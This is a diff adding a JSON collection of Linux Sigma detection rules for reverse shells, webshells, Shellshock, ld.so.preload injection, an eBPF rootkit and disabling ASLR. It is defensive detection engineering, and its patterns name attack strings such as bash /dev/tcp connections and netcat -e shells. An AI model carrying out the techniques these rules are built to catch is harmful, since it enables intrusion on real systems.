+  "logsource_category": "network_connection",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "network_connection",
+  "technique_ids": [
+   "T1059.004"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /bin/bash \u23ce filter: \u23ce   DestinationIp: \u23ce   - 127.0.0.1 \u23ce   - 0.0.0.0 \u23ce condition: selection and not filter",
+  "github_path": "network_connection/net_connection_lnx_back_connect_shell_dev.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml"
+ },
+ {
+  "id": "c6714a24-d7d5-4283-a36b-3ffd091d5f7e",
+  "title": "Potential PHP Reverse Shell",
+  "status": "test",
+  "description": "Detects usage of the PHP CLI with the \"-r\" flag which allows it to run inline PHP code. The rule looks for calls to the \"fsockopen\" function which allows the creation of sockets.\nAttackers often leverage this in combination with functions such as \"exec\" or \"fopen\" to initiate a reverse shell connection.",
+  "author": "@d4ns4n_",
+  "date": "2023-04-07",
+  "modified": "2023-04-07",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|contains: /php \u23ce   CommandLine|contains|all: \u23ce   - ' -r ' \u23ce   - fsockopen \u23ce   CommandLine|contains: \u23ce   - ash \u23ce   - bash \u23ce   - bsh \u23ce   - csh \u23ce   - ksh \u23ce   - pdksh \u23ce   - sh \u23ce   - tcsh \u23ce   - zsh \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_php_reverse_shell.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_php_reverse_shell.yml"
+ },
+ {
+  "id": "259df6bc-003f-4306-9f54-4ff1a08fa38e",
+  "title": "Potential Perl Reverse Shell Execution",
+  "status": "test",
+  "description": "Detects execution of the perl binary with the \"-e\" flag and common strings related to potential reverse shell activity",
+  "author": "@d4ns4n_, Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2023-04-07",
+  "modified": "2023-04-07",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection_img: \u23ce   Image|endswith: /perl \u23ce   CommandLine|contains: ' -e ' \u23ce selection_content: \u23ce - CommandLine|contains|all: \u23ce   - fdopen( \u23ce   - ::Socket::INET \u23ce - CommandLine|contains|all: \u23ce   - Socket \u23ce   - connect \u23ce   - open \u23ce   - exec \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_perl_reverse_shell.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_perl_reverse_shell.yml"
+ },
+ {
+  "id": "7f734ed0-4f47-46c0-837f-6ee62505abd9",
+  "title": "Potential Netcat Reverse Shell Execution",
+  "status": "test",
+  "description": "Detects execution of netcat with the \"-e\" flag followed by common shells. This could be a sign of a potential reverse shell setup.",
+  "author": "@d4ns4n_, Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2023-04-07",
+  "modified": "2023-04-07",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1059"
+  ],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection_nc: \u23ce   Image|endswith: \u23ce   - /nc \u23ce   - /ncat \u23ce selection_flags: \u23ce   CommandLine|contains: \u23ce   - ' -c ' \u23ce   - ' -e ' \u23ce selection_shell: \u23ce   CommandLine|contains: \u23ce   - ' ash' \u23ce   - ' bash' \u23ce   - ' bsh' \u23ce   - ' csh' \u23ce   - ' ksh' \u23ce   - ' pdksh' \u23ce   - ' sh' \u23ce   - ' tcsh' \u23ce   - /bin/ash \u23ce   - /bin/bash \u23ce   - /bin/bsh \u23ce   - /bin/csh \u23ce   - /bin/ksh \u23ce   - /bin/pdksh \u23ce   - /bin/sh \u23ce   - /bin/tcsh \u23ce   - /bin/zsh \u23ce   - $IFSash \u23ce   - $IFSbash \u23ce   - $IFSbsh \u23ce   - $IFScsh \u23ce   - $IFSksh \u23ce   - $IFSpdksh \u23ce   - $IFSsh \u23ce   - $IFStcsh \u23ce   - $IFSzsh \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_netcat_reverse_shell.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_netcat_reverse_shell.yml"
+ },
+ {
+  "id": "c0d3734d-330f-4a03-aae2-65dacc6a8222",
+  "title": "Webshell Remote Command Execution",
+  "status": "test",
+  "description": "Detects possible command execution by web application/web shell",
+  "author": "Ilyas Ochkov, Beyu Denis, oscd.community",
+  "date": "2019-10-12",
+  "modified": "2025-12-05",
+  "level": "critical",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1505.003"
+  ],
+  "falsepositives": [
+   "Admin activity",
+   "Crazy web applications"
+  ],
+  "detection_yaml": "selection: \u23ce   type: SYSCALL \u23ce   SYSCALL: \u23ce   - execve \u23ce   - execveat \u23ce   euid: 33 \u23ce condition: selection",
+  "github_path": "auditd/syscall/lnx_auditd_web_rce.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/syscall/lnx_auditd_web_rce.yml"
+ },
+ {
+  "id": "818f7b24-0fba-4c49-a073-8b755573b9c7",
+  "title": "Linux Webshell Indicators",
+  "status": "test",
+  "description": "Detects suspicious sub processes of web server processes",
+  "author": "Florian Roth (Nextron Systems), Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2021-10-15",
+  "modified": "2022-12-28",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1505.003"
+  ],
+  "falsepositives": [
+   "Web applications that invoke Linux command line tools"
+  ],
+  "detection_yaml": "selection_general: \u23ce   ParentImage|endswith: \u23ce   - /httpd \u23ce   - /lighttpd \u23ce   - /nginx \u23ce   - /apache2 \u23ce   - /node \u23ce   - /caddy \u23ce selection_tomcat: \u23ce   ParentCommandLine|contains|all: \u23ce   - /bin/java \u23ce   - tomcat \u23ce selection_websphere: \u23ce   ParentCommandLine|contains|all: \u23ce   - /bin/java \u23ce   - websphere \u23ce sub_processes: \u23ce   Image|endswith: \u23ce   - /whoami \u23ce   - /ifconfig \u23ce   - /ip \u23ce   - /bin/uname \u23ce   - /bin/cat \u23ce   - /bin/crontab \u23ce   - /hostname \u23ce   - /iptables \u23ce   - /netstat \u23ce   - /pwd \u23ce   - /route \u23ce condition: 1 of selection_* and sub_processes",
+  "github_path": "process_creation/proc_creation_lnx_webshell_detection.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_webshell_detection.yml"
+ },
+ {
+  "id": "8ec2c8b4-557a-4121-b87c-5dfb3a602fae",
+  "title": "JexBoss Command Sequence",
+  "status": "test",
+  "description": "Detects suspicious command sequence that JexBoss",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2017-08-24",
+  "modified": "2025-11-22",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1059.004"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce   '|all': \u23ce   - bash -c /bin/bash \u23ce   - '&/dev/tcp/' \u23ce condition: keywords",
+  "github_path": "builtin/lnx_susp_jexboss.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_susp_jexboss.yml"
+ },
+ {
+  "id": "c8e35e96-19ce-4f16-aeb6-fd5588dc5365",
+  "title": "Suspicious Named Error",
+  "status": "test",
+  "description": "Detects suspicious DNS error messages that indicate a fatal or suspicious error that could be caused by exploiting attempts",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2018-02-20",
+  "modified": "2022-10-05",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "syslog",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1190"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce - ' dropping source port zero packet from ' \u23ce - ' denied AXFR from ' \u23ce - ' exiting (due to fatal error)' \u23ce condition: keywords",
+  "github_path": "builtin/syslog/lnx_syslog_susp_named.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/syslog/lnx_syslog_susp_named.yml"
+ },
+ {
+  "id": "377f33a1-4b36-4ee1-acee-1dbe4b43cfbe",
+  "title": "Suspicious VSFTPD Error Messages",
+  "status": "test",
+  "description": "Detects suspicious VSFTPD error messages that indicate a fatal or suspicious error that could be caused by exploiting attempts",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2017-07-05",
+  "modified": "2021-11-27",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "vsftpd",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1190"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce - 'Connection refused: too many sessions for this address.' \u23ce - 'Connection refused: tcp_wrappers denial.' \u23ce - Bad HTTP verb. \u23ce - port and pasv both active \u23ce - pasv and port both active \u23ce - Transfer done (but failed to open directory). \u23ce - Could not set file modification time. \u23ce - 'bug: pid active in ptrace_sandbox_free' \u23ce - PTRACE_SETOPTIONS failure \u23ce - 'weird status:' \u23ce - couldn't handle sandbox event \u23ce - syscall * out of bounds \u23ce - 'syscall not permitted:' \u23ce - 'syscall validate failed:' \u23ce - Input line too long. \u23ce - poor buffer accounting in str_netfd_alloc \u23ce - vsf_sysutil_read_loop \u23ce condition: keywords",
+  "github_path": "builtin/vsftpd/lnx_vsftpd_susp_error_messages.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/vsftpd/lnx_vsftpd_susp_error_messages.yml"
+ },
+ {
+  "id": "179b3686-6271-4d87-807d-17d843a8af73",
+  "title": "Suspicious Filename with Embedded Base64 Commands",
+  "status": "experimental",
+  "description": "Detects files with specially crafted filenames that embed Base64-encoded bash payloads designed to execute when processed by shell scripts.\nThese filenames exploit shell interpretation quirks to trigger hidden commands, a technique observed in VShell malware campaigns.",
+  "author": "@kostastsale",
+  "date": "2025-11-22",
+  "modified": "2025-11-22",
+  "level": "high",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [
+   "T1027",
+   "T1059.004"
+  ],
+  "falsepositives": [
+   "Legitimate files with similar naming patterns (very unlikely)."
+  ],
+  "detection_yaml": "selection: \u23ce   TargetFilename|contains: \u23ce   - '{echo' \u23ce   - '{base64,-d}' \u23ce condition: selection",
+  "github_path": "file_event/file_event_lnx_susp_filename_with_embedded_base64_command.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_filename_with_embedded_base64_command.yml"
+ },
+ {
+  "id": "c67e0c98-4d39-46ee-8f6b-437ebf6b950e",
+  "title": "Shellshock Expression",
+  "status": "test",
+  "description": "Detects shellshock expressions in log files",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2017-03-14",
+  "modified": "2022-10-09",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1505.003"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce - (){:;}; \u23ce - () {:;}; \u23ce - () { :;}; \u23ce - () { :; }; \u23ce condition: keywords",
+  "github_path": "builtin/lnx_shellshock.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shellshock.yml"
+ },
+ {
+  "id": "2fade0b6-7423-4835-9d4f-335b39b83867",
+  "title": "Shell Execution Of Process Located In Tmp Directory",
+  "status": "test",
+  "description": "Detects execution of shells from a parent process located in a temporary (/tmp) directory",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-06-02",
+  "modified": "2023-06-02",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   ParentImage|startswith: /tmp/ \u23ce   Image|endswith: \u23ce   - /bash \u23ce   - /csh \u23ce   - /dash \u23ce   - /fish \u23ce   - /ksh \u23ce   - /sh \u23ce   - /zsh \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_susp_shell_child_process_from_parent_tmp_folder.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_shell_child_process_from_parent_tmp_folder.yml"
+ },
+ {
+  "id": "35a05c60-9012-49b6-a11f-6bab741c9f74",
+  "title": "Wget Creating Files in Tmp Directory",
+  "status": "test",
+  "description": "Detects the use of wget to download content in a temporary directory such as \"/tmp\" or \"/var/tmp\"",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-06-02",
+  "modified": "2023-06-02",
+  "level": "medium",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [
+   "T1105"
+  ],
+  "falsepositives": [
+   "Legitimate downloads of files in the tmp folder."
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /wget \u23ce   TargetFilename|startswith: \u23ce   - /tmp/ \u23ce   - /var/tmp/ \u23ce condition: selection",
+  "github_path": "file_event/file_event_lnx_wget_download_file_in_tmp_dir.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_wget_download_file_in_tmp_dir.yml"
+ },
+ {
+  "id": "2dad0cba-c62a-4a4f-949f-5f6ecd619769",
+  "title": "Split A File Into Pieces - Linux",
+  "status": "test",
+  "description": "Detection use of the command \"split\" to split files into parts and possible transfer.",
+  "author": "Igor Fits, oscd.community",
+  "date": "2020-10-15",
+  "modified": "2022-11-28",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1030"
+  ],
+  "falsepositives": [
+   "Legitimate administrative activity"
+  ],
+  "detection_yaml": "selection: \u23ce   type: SYSCALL \u23ce   comm: split \u23ce condition: selection",
+  "github_path": "auditd/syscall/lnx_auditd_split_file_into_pieces.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/syscall/lnx_auditd_split_file_into_pieces.yml"
+ },
+ {
+  "id": "9d4548fa-bba0-4e88-bd66-5d5bf516cda0",
+  "title": "Masquerading as Linux Crond Process",
+  "status": "test",
+  "description": "Masquerading occurs when the name or location of an executable, legitimate or malicious, is manipulated or abused for the sake of evading defenses and observation.\nSeveral different variations of this technique have been observed.",
+  "author": "Timur Zinniatullin, oscd.community",
+  "date": "2019-10-21",
+  "modified": "2023-08-22",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1036.003"
+  ],
+  "falsepositives": [],
+  "detection_yaml": "selection: \u23ce   type: execve \u23ce   a0: cp \u23ce   a1: /bin/sh \u23ce   a2|endswith: /crond \u23ce condition: selection",
+  "github_path": "auditd/execve/lnx_auditd_masquerading_crond.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/execve/lnx_auditd_masquerading_crond.yml"
+ },
+ {
+  "id": "d08722cd-3d09-449a-80b4-83ea2d9d4616",
+  "title": "Hidden Files and Directories",
+  "status": "test",
+  "description": "Detects adversary creating hidden file or directory, by detecting directories or files with . as the first character",
+  "author": "Pawel Mazur",
+  "date": "2021-09-06",
+  "modified": "2025-06-16",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1564.001"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection_commands: \u23ce   type: EXECVE \u23ce   a0: \u23ce   - mkdir \u23ce   - nano \u23ce   - touch \u23ce   - vi \u23ce   - vim \u23ce selection_arguments: \u23ce - a1|re: (^|\\/)\\.[^.\\/] \u23ce - a2|re: (^|\\/)\\.[^.\\/] \u23ce condition: all of selection_*",
+  "github_path": "auditd/execve/lnx_auditd_hidden_files_directories.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/execve/lnx_auditd_hidden_files_directories.yml"
+ },
+ {
+  "id": "9e1bef8d-0fff-46f6-8465-9aa54e128c1e",
+  "title": "Use Of Hidden Paths Or Files",
+  "status": "test",
+  "description": "Detects calls to hidden files or files located in hidden directories in NIX systems.",
+  "author": "David Burkett, @signalblur",
+  "date": "2022-12-30",
+  "modified": "2022-12-30",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1574.001"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   type: PATH \u23ce   name|contains: /. \u23ce filter: \u23ce   name|contains: \u23ce   - /.cache/ \u23ce   - /.config/ \u23ce   - /.pyenv/ \u23ce   - /.rustup/toolchains \u23ce condition: selection and not filter",
+  "github_path": "auditd/path/lnx_auditd_hidden_binary_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/path/lnx_auditd_hidden_binary_execution.yml"
+ },
+ {
+  "id": "106d7cbd-80ff-4985-b682-a7043e5acb72",
+  "title": "Loading of Kernel Module via Insmod",
+  "status": "test",
+  "description": "Detects loading of kernel modules with insmod command.\nLoadable Kernel Modules (LKMs) are pieces of code that can be loaded and unloaded into the kernel upon demand.\nAdversaries may use LKMs to obtain persistence within the system or elevate the privileges.",
+  "author": "Pawel Mazur",
+  "date": "2021-11-02",
+  "modified": "2022-12-25",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1547.006"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   type: SYSCALL \u23ce   comm: insmod \u23ce   exe: /usr/bin/kmod \u23ce condition: selection",
+  "github_path": "auditd/syscall/lnx_auditd_load_module_insmod.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/syscall/lnx_auditd_load_module_insmod.yml"
+ },
+ {
+  "id": "7e3c4651-c347-40c4-b1d4-d48590fdf684",
+  "title": "Code Injection by ld.so Preload",
+  "status": "test",
+  "description": "Detects the ld.so preload persistence file. See `man ld.so` for more information.",
+  "author": "Christian Burkard (Nextron Systems)",
+  "date": "2021-05-05",
+  "modified": "2022-10-09",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1574.006"
+  ],
+  "falsepositives": [
+   "Rare temporary workaround for library misconfiguration"
+  ],
+  "detection_yaml": "keywords: \u23ce - /etc/ld.so.preload \u23ce condition: keywords",
+  "github_path": "builtin/lnx_ldso_preload_injection.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_ldso_preload_injection.yml"
+ },
+ {
+  "id": "4b3cb710-5e83-4715-8c45-8b2b5b3e5751",
+  "title": "Modification of ld.so.preload",
+  "status": "test",
+  "description": "Identifies modification of ld.so.preload for shared object injection. This technique is used by attackers to load arbitrary code into processes.",
+  "author": "E.M. Anhaus (originally from Atomic Blue Detections, Tony Lambert), oscd.community",
+  "date": "2019-10-24",
+  "modified": "2021-11-27",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1574.006"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   type: PATH \u23ce   name: /etc/ld.so.preload \u23ce condition: selection",
+  "github_path": "auditd/path/lnx_auditd_ld_so_preload_mod.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/path/lnx_auditd_ld_so_preload_mod.yml"
+ },
+ {
+  "id": "4cad6c64-d6df-42d6-8dae-eb78defdc415",
+  "title": "Potential Linux Process Code Injection Via DD Utility",
+  "status": "test",
+  "description": "Detects the injection of code by overwriting the memory map of a Linux process using the \"dd\" Linux command.",
+  "author": "Joseph Kamau",
+  "date": "2023-12-01",
+  "modified": "2023-12-01",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1055.009"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /dd \u23ce   CommandLine|contains|all: \u23ce   - of= \u23ce   - /proc/ \u23ce   - /mem \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_dd_process_injection.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_dd_process_injection.yml"
+ },
+ {
+  "id": "22236d75-d5a0-4287-bf06-c93b1770860f",
+  "title": "Triple Cross eBPF Rootkit Install Commands",
+  "status": "test",
+  "description": "Detects default install commands of the Triple Cross eBPF rootkit based on the \"deployer.sh\" script",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-07-05",
+  "modified": "2022-07-05",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1014"
+  ],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /sudo \u23ce   CommandLine|contains|all: \u23ce   - ' tc ' \u23ce   - ' enp0s3 ' \u23ce   CommandLine|contains: \u23ce   - ' qdisc ' \u23ce   - ' filter ' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_triple_cross_rootkit_install.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_triple_cross_rootkit_install.yml"
+ },
+ {
+  "id": "0326c3c8-7803-4a0f-8c5c-368f747f7c3e",
+  "title": "Triple Cross eBPF Rootkit Execve Hijack",
+  "status": "test",
+  "description": "Detects execution of a the file \"execve_hijack\" which is used by the Triple Cross rootkit as a way to elevate privileges",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-07-05",
+  "modified": "2022-07-05",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /sudo \u23ce   CommandLine|contains: execve_hijack \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_triple_cross_rootkit_execve_hijack.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_triple_cross_rootkit_execve_hijack.yml"
+ },
+ {
+  "id": "1a2ea919-d11d-4d1e-8535-06cda13be20f",
+  "title": "Triple Cross eBPF Rootkit Default Persistence",
+  "status": "test",
+  "description": "Detects the creation of \"ebpfbackdoor\" files in both \"cron.d\" and \"sudoers.d\" directories. Which both are related to the TripleCross persistence method",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-07-05",
+  "modified": "2022-12-31",
+  "level": "high",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [
+   "T1053.003"
+  ],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection: \u23ce   TargetFilename|endswith: ebpfbackdoor \u23ce condition: selection",
+  "github_path": "file_event/file_event_lnx_triple_cross_rootkit_persistence.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_triple_cross_rootkit_persistence.yml"
+ },
+ {
+  "id": "c0239255-822c-4630-b7f1-35362bcb8f44",
+  "title": "Triple Cross eBPF Rootkit Default LockFile",
+  "status": "test",
+  "description": "Detects the creation of the file \"rootlog\" which is used by the TripleCross rootkit as a way to check if the backdoor is already running.",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-07-05",
+  "modified": "2022-12-31",
+  "level": "high",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection: \u23ce   TargetFilename: /tmp/rootlog \u23ce condition: selection",
+  "github_path": "file_event/file_event_lnx_triple_cross_rootkit_lock_file.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_triple_cross_rootkit_lock_file.yml"
+ },
+ {
+  "id": "0fadd880-6af3-4610-b1e5-008dc3a11b8a",
+  "title": "Potential Suspicious BPF Activity - Linux",
+  "status": "test",
+  "description": "Detects the presence of \"bpf_probe_write_user\" BPF helper-generated warning messages. Which could be a sign of suspicious eBPF activity on the system.",
+  "author": "Red Canary (idea), Nasreddine Bencherchali",
+  "date": "2023-01-25",
+  "modified": "2023-01-25",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce - bpf_probe_write_user \u23ce condition: selection",
+  "github_path": "builtin/lnx_potential_susp_ebpf_activity.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_potential_susp_ebpf_activity.yml"
+ },
+ {
+  "id": "e497a24e-9345-4a62-9803-b06d7d7cb132",
+  "title": "ASLR Disabled Via Sysctl or Direct Syscall - Linux",
+  "status": "experimental",
+  "description": "Detects actions that disable Address Space Layout Randomization (ASLR) in Linux, including:\n  - Use of the `personality` syscall with the ADDR_NO_RANDOMIZE flag (0x0040000)\n  - Modification of the /proc/sys/kernel/randomize_va_space file\n  - Execution of the `sysctl` command to set `kernel.randomize_va_space=0`\nDisabling ASLR is often used by attackers during exploit development or to bypass memory protection mechanisms.\nA successful use of these methods can reduce the effectiveness of ASLR and make memory corruption attacks more reliable.",
+  "author": "Milad Cheraghi",
+  "date": "2025-05-26",
+  "modified": "2025-12-05",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1055.009",
+   "T1685"
+  ],
+  "falsepositives": [
+   "Debugging or legitimate software testing"
+  ],
+  "detection_yaml": "selection_syscall: \u23ce   type: SYSCALL \u23ce   SYSCALL: personality \u23ce   a0: 40000 \u23ce selection_sysctl: \u23ce   type: EXECVE \u23ce   a0: sysctl \u23ce   a1: -w \u23ce   a2: kernel.randomize_va_space=0 \u23ce condition: 1 of selection_*",
+  "github_path": "auditd/lnx_auditd_disable_aslr_protection.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/lnx_auditd_disable_aslr_protection.yml"
+ },
+ {
+  "id": "11701de9-d5a5-44aa-8238-84252f131895",
+  "title": "Docker Container Discovery Via Dockerenv Listing",
+  "status": "test",
+  "description": "Detects listing or file reading of \".dockerenv\" which can be a sing of potential container discovery",
+  "author": "Seth Hanford",
+  "date": "2023-08-23",
+  "modified": "2023-08-23",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1082"
+  ],
+  "falsepositives": [
+   "Legitimate system administrator usage of these commands",
+   "Some container tools or deployments may use these techniques natively to determine how they proceed with execution, and will need to be filtered"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: \u23ce   - /cat \u23ce   - /dir \u23ce   - /find \u23ce   - /ls \u23ce   - /stat \u23ce   - /test \u23ce   - grep \u23ce   CommandLine|endswith: .dockerenv \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_susp_dockerenv_recon.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_dockerenv_recon.yml"
+ }
+]
